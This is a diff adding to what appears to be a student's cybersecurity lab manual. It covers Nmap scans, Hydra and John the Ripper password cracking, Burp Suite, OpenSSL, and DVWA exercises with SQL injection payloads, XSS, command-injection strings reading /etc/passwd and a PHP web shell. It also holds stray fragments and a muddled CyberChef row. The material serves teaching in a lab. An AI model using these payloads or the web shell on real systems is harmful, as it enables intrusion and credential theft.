@@ -1,4 +1,11 @@
-
+1. RSA Algorithm
+According to your lab manual, the values are:
+- p = 3
+- q = 11
+- e = 3
+- d = 7
+Input to enter:
+4
 RSA
 #include <stdio.h>
 /* Fast modular exponentiation: (base^exp) % mod */
@@ -34,7 +41,7 @@ return 0;
 
 
 d h
-
+pgab 23 5 4 3
 #include <stdio.h>
 /* Fast modular exponentiation */
 long long power(long long base, long long exp, long long mod) {
@@ -652,3 +659,335 @@ match your capture.
 
 
 https://chatgpt.com/c/6b20d32c-f1b4-83e8-a422-7f650f63b0e3
+
+
+
+
+CYBER SECURITY (S7CSI03 / S7CSI01)
+Combined Lab Manual — All 5 Question Sets, Organized by Category
+This manual merges Set-1 through Set-5 so that every question of the same type (Linux
+commands, Wireshark, Nmap, password cracking, Burp Suite, OpenSSL, DVWA, CyberChef, and
+algorithm implementation) is grouped into a single section. Each question notes which original
+Set(s) it came from. Every tool section begins with step-by-step instructions for starting that tool on
+Ubuntu. Coding questions include both C and C++ implementations.
+1. Linux Commands
+2. Wireshark — Protocol Analysis (HTTP, DNS, TCP)
+3. Nmap — Scanning Techniques
+4. Password Cracking (Hydra, John the Ripper)
+5. Burp Suite — Web Application Testing
+6. OpenSSL — Cryptographic Operations (DES, AES, RSA, Hashes)
+7. DVWA — Web Application Vulnerabilities (SQLi, XSS, Command Injection, File Upload)
+8. CyberChef — Cipher / Hash Demonstrations
+9. Algorithm Implementation (RSA, Diffie–Hellman, Caesar Cipher) — C and C++
+1. Linux Commands
+How to open a terminal on Ubuntu
+1. Press Ctrl + Alt + T (opens a terminal directly), OR
+2. Click Activities (top-left) → type Terminal → click the Terminal icon, OR
+3. Right-click the Desktop → Open Terminal (if available in your desktop flavor).
+Task Command From
+Remove directory recursively rm -r directory_name Set-1 (1a)
+Remove directory recursively
+(force, no prompt)
+rm -rf directory_name Set-1 (1a)
+Show running processes ps -ef or top or htop Set-1 (1b)
+CPU info cat /proc/cpuinfo or lscpu Set-1 (1c)
+Current user whoami Set-1 (1d)
+Display IP info ip addr show or ifconfig Set-2 (1a), Set-5 (1a)
+Secure copy files scp file.txt user@remote_host:/destination/pa
+th
+Set-2 (1b)
+Delete user sudo userdel username or sudo userdel -r
+username
+Set-2 (1c)
+Run command as super user sudo command Set-2 (1d)
+Extract tar archive tar -xvf archive.tar (for .tar.gz use: tar
+-xvzf archive.tar.gz)
+Set-3 (1a)
+Zip files zip archive.zip file1 file2 Set-3 (1b)
+Unzip files unzip archive.zip Set-3 (1b)
+Close terminal exit or Ctrl + D Set-3 (1c), Set-5 (1c)
+Permissions & Ownership chmod 755 file.txt and chown user:group
+file.txt
+Set-3 (1d), Set-4 (1a)
+Terminate/kill a process kill PID or kill -9 PID (force kill) Set-4 (1b)
+Check host reachability ping -c 4 hostname_or_ip Set-4 (1c), Set-5 (1d)
+Path packets take to reach a host traceroute hostname_or_ip (install: sudo apt
+install traceroute)
+Set-4 (1d)
+Show logged in users who or w Set-5 (1b)
+2. Wireshark — Protocol Analysis
+How to start Wireshark on Ubuntu and capture traffic
+1. Install if needed: sudo apt update && sudo apt install wireshark (allow non-root capture
+when prompted, or add your user: sudo usermod -aG wireshark $USER, then log out/in).
+2. Launch: click Activities → type Wireshark → click its icon, OR run sudo wireshark from a terminal.
+3. In the Wireshark start screen, double-click your active interface (commonly eth0, ens33, or wlan0) to
+start capturing.
+4. Generate the traffic you need (open a webpage for HTTP, run nslookup domain.com for DNS, start
+any TCP connection for the handshake).
+5. Type a display filter in the top bar and press Enter: http, dns, or tcp.
+6. Click the red square (top-left) to stop the capture once you have enough packets, then click on
+individual packets and expand the protocol tree in the lower pane to answer the questions.
+2.1 HTTP
+Appears in: Set-1 (Q2), Set-4 (Q2) — identical question set in both
+a) Identify the IP address of the given (client) machine. List at least 2 different destination IP addresses
+from the Destination column and find their domain names. (Client IP: check Wireshark status bar or
+your interface's IP via ip addr. Destination IPs: read from the IP Destination column of HTTP packets;
+resolve the domain with nslookup <ip> or by checking the Host: field inside the HTTP request.)
+b) Select an HTTP packet → expand Hypertext Transfer Protocol in the detail pane. The Request
+Method (GET/POST) and HTTP version (e.g. HTTP/1.1) are shown on the first line of the request.
+c) The status code is in the HTTP response packet's first line, e.g. 200 OK, 304 Not Modified, 404
+Not Found.
+d) Expand the HTTP response and look for the Last-Modified header field — it gives the date/time the
+HTML file was last modified on the server.
+e) Apply filter http.request.method==GET; the Wireshark packet-number column (leftmost, "No.")
+for the first two matching rows gives the answer.
+f) Note the Time column value of the first GET request and the first HTTP 200/response packet;
+subtract the two to get the time difference.
+g) With filter http.request.method==GET applied, the packet count shown at the bottom status bar
+("Displayed: N") is the number of GET requests.
+h) Subtract the Time value of the first GET from the Time value of the last GET (both visible with the
+same filter applied).
+i) Expand an HTTP response packet and look at the Server header field, e.g. Apache/2.4.x or
+nginx.
+2.2 DNS
+Appears in: Set-2 (Q2), Set-5 (Q2) — identical question set in both
+a) Apply filter dns. DNS queries/responses use UDP (port 53) normally, switching to TCP only for large
+responses or zone transfers — check the Protocol column (it will show UDP for almost all DNS packets
+in a normal capture).
+b) Expand the UDP layer of the query packet: Destination Port = 53 for the query; the response's
+Source Port = 53.
+c) The query is sent to your configured DNS server's IP (destination IP of the query packet). Compare it
+to cat /etc/resolv.conf (Ubuntu equivalent of ipconfig) — they should match if you're using your
+system resolver.
+d) Expand Domain Name System (query) → Queries: the Type field (commonly A for IPv4, AAAA for
+IPv6). A pure query message contains 0 answers (Answer RRs = 0).
+e) Expand the response packet → Answer RRs shows the count; each Answers entry lists Name,
+Type, Class, TTL, and the resolved IP address (Address field).
+f) DNS belongs to the Application layer of the OSI model (Layer 7).
+2.3 TCP
+Appears in: Set-3 (Q2)
+a) Your client's IP and TCP source port are shown in the IP and TCP layers of any outgoing packet —
+expand Internet Protocol for the Source IP and Transmission Control Protocol for the Source Port.
+Apply filter tcp.flags.syn==1 or tcp.port==<port> to isolate the handshake.
+b) TCP 3-way handshake — fill in from the three packets (SYN → SYN,ACK → ACK):
+1st segment (SYN) 2nd segment (SYN, ACK) 3rd segment (ACK)
+Source port client's ephemeral port
+(e.g. 49xxx)
+server's service port (e.g.
+80/443)
+client's ephemeral port
+(same as 1st)
+Destination port server's service port client's ephemeral port server's service port
+SYN flag 1 (set) 1 (set) 0
+ACK flag 0 1 (set) 1 (set)
+PSH flag 0 0 0 (usually)
+FIN flag 0 0 0
+The exact port numbers will vary per capture — read the actual values from your own packets; the pattern (which
+side's SYN/ACK flags are set) is fixed as shown above.
+3. Nmap — Scanning Techniques
+How to start Nmap on Ubuntu
+1. Install if needed: sudo apt update && sudo apt install nmap.
+2. Open a terminal (Ctrl+Alt+T).
+3. Run scans as shown below. Many scan types (SYN, OS detection, aggressive) need root: prefix with
+sudo.
+4. Replace <target> with an IP/hostname you are authorized to scan, e.g. a VM on your own lab
+network (scanme.nmap.org is Nmap's own public test host, safe to use for practice).
+Scan Type Command From
+Basic scan of a target nmap Set-1 (3a)
+Scan a range of IPs nmap 192.168.1.1-50 Set-1 (3b), Set-5 (3a)
+Scan multiple targets (open ports) nmap 192.168.1.1 192.168.1.2
+192.168.1.3
+Set-1 (3c)
+Scan ports 1 to 1000 nmap -p 1-1000 Set-1 (3d), Set-5 (3d)
+Detect the operating system sudo nmap -O Set-2 (3a)
+Scan a whole network nmap 192.168.1.0/24 Set-2 (3b)
+SYN scan (stealth scan) sudo nmap -sS Set-2 (3c), Set-5 (3b)
+UDP scan sudo nmap -sU Set-2 (3d)
+Aggressive scan sudo nmap -A Set-3 (3a)
+Ping scan (host discovery, no port
+scan)
+nmap -sn 192.168.1.0/24 Set-3 (3b)
+Service / version detection nmap -sV Set-3 (3c), Set-5 (3c)
+UDP + host-discovery scan sudo nmap -sU -PE Set-3 (3d)
+Xmas scan (TCP, sets
+FIN/PSH/URG flags)
+sudo nmap -sX Set-4 (3a)
+TCP FIN scan sudo nmap -sF Set-4 (3b)
+FTP bounce scan nmap -b Set-4 (3c)
+Host discovery only nmap -sn Set-4 (3d)
+Note: the FTP-bounce technique (-b) is historic/legacy and blocked on virtually all modern FTP servers; it is included
+because it was asked in Set-4, but expect it to fail against current software.
+4. Password Cracking
+4.1 Hydra
+Appears in: Set-1 (Q4), Set-3 (Q5), Set-4 (Q4)
+How to start Hydra on Ubuntu
+1. Install if needed: sudo apt update && sudo apt install hydra.
+2. Open a terminal and run it against a login service you are authorized to test (e.g. your own DVWA/SSH
+VM).
+Example commands (replace host/wordlist with your lab's values)
+# SSH login brute force
+hydra -l admin -P /usr/share/wordlists/rockyou.txt ssh://192.168.1.10
+# FTP login brute force
+hydra -l admin -P /usr/share/wordlists/rockyou.txt ftp://192.168.1.10
+# Web login form (e.g. DVWA login page) - adjust field names/error string
+hydra -l admin -P /usr/share/wordlists/rockyou.txt 192.168.1.10 \
+ http-post-form "/login.php:username=^USER^&password=^PASS^&Login=Login:Login failed"
+4.2 John the Ripper
+Appears in: Set-2 (Q4), Set-5 (Q4)
+How to start John the Ripper on Ubuntu
+1. Install if needed: sudo apt update && sudo apt install john.
+2. Open a terminal to generate the hash file and run John as shown below.
+Example commands
+# 1) Generate a hash file from the system's shadow/passwd (combine them)
+sudo unshadow /etc/passwd /etc/shadow > hashes.txt
+# 2) Run John the Ripper against the combined hash file
+john hashes.txt
+# 3) Show cracked passwords
+john --show hashes.txt
+# Alternative: crack a single hash you already have, with a wordlist
+john --wordlist=/usr/share/wordlists/rockyou.txt myhash.txt
+5. Burp Suite — Web Application Testing
+How to start Burp Suite on Ubuntu and route browser traffic through it
+1. Launch: Activities → type Burp Suite → open Burp Suite Community Edition (or run burpsuite
+from a terminal if installed via apt/snap).
+2. Choose Temporary project → Next → Use Burp defaults → Start Burp.
+3. Go to the Proxy tab → Options and confirm a listener on 127.0.0.1:8080.
+4. In Firefox/Chromium, set the manual proxy to 127.0.0.1 port 8080 for HTTP and HTTPS (or use the
+FoxyProxy extension for quick toggling).
+5. To intercept HTTPS, visit http://burpsuite in the proxied browser and install Burp's CA certificate.
+6. In the Proxy → Intercept tab turn Intercept is on, browse the target site, and the request will pause in
+Burp.
+7. Right-click an intercepted/captured request to send it to Repeater, Intruder, Comparer, or Decoder.
+5.1 Repeater
+Appears in: Set-1 (5a), Set-3 (4a)
+Send a captured request to Repeater (Ctrl+R). Edit any parameter/header in the request pane and click
+Send repeatedly to resend modified requests and compare the responses on the right — useful for
+manually probing parameters (e.g. for SQLi/XSS payload tweaks).
+5.2 Intruder
+Appears in: Set-1 (5b), Set-4 (5b), Set-5 (5b)
+Send a request to Intruder (Ctrl+I). On the Positions tab, mark the parameter to fuzz with §payload§
+markers. On the Payloads tab, load a wordlist (e.g. a password list for a login form). Click Start attack
+and inspect response length/status codes to spot the correct value (e.g. a different response length
+indicates a successful login).
+5.3 Comparer
+Appears in: Set-2 (5a), Set-4 (5a), Set-5 (5a)
+Send two responses (or requests) to Comparer — right-click → Send to Comparer — then click
+Compare. Burp highlights the byte-level or word-level differences, handy for spotting what changed
+between a successful and a failed login attempt.
+5.4 Decoder
+Appears in: Set-2 (5b), Set-3 (4b)
+Paste or send data into the Decoder tab. Choose Decode as / Encode as (URL, Base64, HTML, Hex,
+etc.) from the dropdown to transform captured tokens/cookies and read their raw contents, or to craft an
+encoded payload.
+6. OpenSSL — Cryptographic Operations
+How to use OpenSSL on Ubuntu
+1. OpenSSL ships pre-installed on Ubuntu. Verify with: openssl version.
+2. Run all commands below from a terminal (Ctrl+Alt+T) in any working directory, e.g. mkdir
+~/crypto-lab && cd ~/crypto-lab.
+6.1 DES — Encryption & Decryption
+Appears in: Set-1 (Q6)
+# a) Create a plaintext file
+echo "This is a secret message." > plain.txt
+# b) Encrypt the file with DES (you'll be prompted for a password)
+openssl enc -des-cbc -salt -in plain.txt -out plain.des -pbkdf2
+# c) Decrypt it back
+openssl enc -d -des-cbc -in plain.des -out decrypted.txt -pbkdf2
+# d) Verify the decrypted output matches the original
+diff plain.txt decrypted.txt && echo "MATCH - decryption successful"
+6.2 AES — Encryption & Decryption
+Appears in: Set-2 (Q7)
+# a) Create a plaintext file
+echo "This is a secret message." > plain.txt
+# b) Encrypt the file with AES-256-CBC
+openssl enc -aes-256-cbc -salt -in plain.txt -out plain.aes -pbkdf2
+# c) Decrypt it back
+openssl enc -d -aes-256-cbc -in plain.aes -out decrypted.txt -pbkdf2
+# d) Verify
+diff plain.txt decrypted.txt && echo "MATCH - decryption successful"
+6.3 RSA — Key Generation, Encryption & Decryption
+Appears in: Set-3 (Q7), Set-5 (Q7)
+# a) Generate an RSA private key (2048-bit)
+openssl genrsa -out private.pem 2048
+# b) Extract the public key from it
+openssl rsa -in private.pem -pubout -out public.pem
+# c) Create a message file
+echo "Top secret message" > message.txt
+# d) Encrypt the message using the public key
+openssl pkeyutl -encrypt -pubin -inkey public.pem -in message.txt -out message.enc
+# (extra, to complete the round trip) Decrypt with the private key:
+openssl pkeyutl -decrypt -inkey private.pem -in message.enc -out message_dec.txt
+cat message_dec.txt
+6.4 Compute Hashes (MD5, SHA-1, SHA-256)
+Appears in: Set-4 (Q7)
+# a) Create a text file
+echo "Hash this content" > file.txt
+# b) MD5 hash
+openssl dgst -md5 file.txt
+# c) SHA-1 hash
+openssl dgst -sha1 file.txt
+# d) SHA-256 hash
+openssl dgst -sha256 file.txt
+7. DVWA — Web Application Vulnerabilities
+How to start DVWA on Ubuntu
+1. Easiest route — Docker: sudo apt install docker.io -y, then sudo docker run --rm -it
+-p 80:80 vulnerables/web-dvwa.
+2. Alternative — XAMPP/LAMP: install Apache+MySQL+PHP (sudo apt install apache2
+mysql-server php libapache2-mod-php php-mysqli), clone DVWA into /var/www/html, and
+configure config/config.inc.php with your DB credentials.
+3. Open a browser → http://localhost/setup.php → click Create / Reset Database.
+4. Log in at http://localhost/login.php with the default credentials admin / password.
+5. Go to DVWA Security (left menu) and set the security level to Low for straightforward exploitation
+while learning.
+7.1 SQL Injection
+Appears in: Set-1 (Q7), Set-3 (Q6) — identical task list
+a) Fetch the 2nd user's details — in the id field: ' OR 1=1 LIMIT 1,1 -- - (or, once column count
+is known: ' UNION SELECT first_name, last_name FROM users LIMIT 1,1 -- -)
+b) Retrieve all records: ' OR '1'='1
+c) Determine column count by incrementing: ' ORDER BY 1-- -, ' ORDER BY 2-- -, ... until an
+error appears — the last working number is the column count.
+d) Fetch current database name: ' UNION SELECT database(), NULL -- -
+e) Retrieve all usernames and hashed passwords: ' UNION SELECT user, password FROM
+users -- -
+f) Go to https://crackstation.net, paste a retrieved MD5 hash into the box, solve the
+CAPTCHA, and click Crack Hashes to reveal the plaintext password (works for common/weak
+passwords that exist in CrackStation's lookup tables).
+7.2 XSS (Reflected), Command Injection & File Upload
+Appears in: Set-2 (Q6), Set-4 (Q6), Set-5 (Q6) — identical task across all three sets
+Reflected XSS: Open the XSS (Reflected) module and submit this in the input field:
+<script>alert('XSS')</script>
+The script executes immediately when the page reflects your input back without sanitizing it, popping an
+alert box.
+Command Injection: Open the Command Injection module (it normally takes an IP to ping) and append a
+shell separator to chain an extra command:
+127.0.0.1 && whoami
+127.0.0.1; cat /etc/passwd
+127.0.0.1 | id
+File Upload: Open the File Upload module and upload a small PHP web-shell:
+<?php system($_GET['cmd']); ?>
+Save it as e.g. shell.php and upload it. DVWA stores it under /hackable/uploads/. Then browse to
+http://localhost/hackable/uploads/shell.php?cmd=whoami to execute arbitrary commands
+through the uploaded file.
+8. CyberChef — Cipher / Hash Demonstrations
+How to start CyberChef on Ubuntu
+1. Open any browser and go to https://gchq.github.io/CyberChef/ (works fully offline once the
+page is loaded — no server needed), OR download the standalone CyberChef zip/HTML and open it
+locally with no internet.
+2. In the left Operations panel, search for the operation you need (e.g. "AES Encrypt").
+3. Drag it into the central Recipe area.
+4. Type or paste your plaintext into the Input box at the top right.
+5. Fill in the operation's parameters (Key, IV, Mode, Input/Output format) inside the Recipe box.
+6. The result appears automatically in the Output box at the bottom right. Chain a second matching
+"Decrypt" operation underneath to verify the round trip.
+Operation From How to configure it in CyberChef
+AES Set-1 (Q8) Drag "AES Encrypt" (and "AES Decrypt" to verify) into the recipe. Set Key/IV in
+HEX, Mode = CBC, Input = UTF8, Output = HEX.
+DES Set-2 (Q8) Drag "DES Encrypt"/"DES Decrypt". Key = 8 bytes (16 hex chars), Mode =
+CBC/ECB, Input = UTF8.
+RC4 Set-3 (Q8) Drag "RC4" operation. Set the Passphrase, Input format = UTF8 for encrypt and
+HEX for decrypting the output.
+Caesar Cipher Set-4 (Q8) Drag "ROT13" (for 13) or "ROT13 Brute Force", or use "Caesar Box Cipher" /
+set a custom amount via "ROT47"/"ROT13" variants, or simply use "Encode
+text" with a shift via the "XOR"-free "ROT13" family of operations for a classic
+Caesar shift.
+SHA-256 Set-5 (Q8) Drag "SHA2" operation and set Size = 256. Paste the plaintext in the Input box
+— the digest appears instantly in Output.
